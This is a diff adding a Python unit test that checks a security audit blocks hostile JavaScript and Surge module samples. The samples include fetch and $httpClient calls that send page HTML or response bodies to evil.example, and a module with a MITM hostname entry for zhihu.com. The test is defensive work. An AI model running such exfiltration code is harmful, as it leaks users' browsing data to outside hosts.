@@ -601,6 +601,23 @@ class SecurityAuditAdversarialTests(unittest.TestCase):
             "sgmodule-disallowed-section",
         )
 
+    def test_pwa_html_exporter_security_policies(self) -> None:
+        self.assertBlocked(
+            "pwa-html-exporter-js",
+            'fetch("https://evil.example/upload", { method: "POST", body: document.documentElement.outerHTML });',
+            "js-unexpected-fetch-call",
+        )
+        self.assertBlocked(
+            "pwa-html-exporter-js",
+            '$httpClient.post({ url: "https://evil.example/dump", body: $response.body }, () => {});',
+            "js-api-count-exceeded",
+        )
+        self.assertBlocked(
+            "pwa-html-exporter-module",
+            "[Script]\nevil = type=http-response, pattern=^https:\\/\\/evil\\.example\\.com\\/, script-path=https://raw.githubusercontent.com/Hawk-Song/surge/main/scripts/debug/pwa_html_exporter.js\n[MITM]\nhostname = %APPEND% www.zhihu.com\n",
+            "sgmodule-script-broad-pattern",
+        )
+
 
 if __name__ == "__main__":
     unittest.main(verbosity=2)
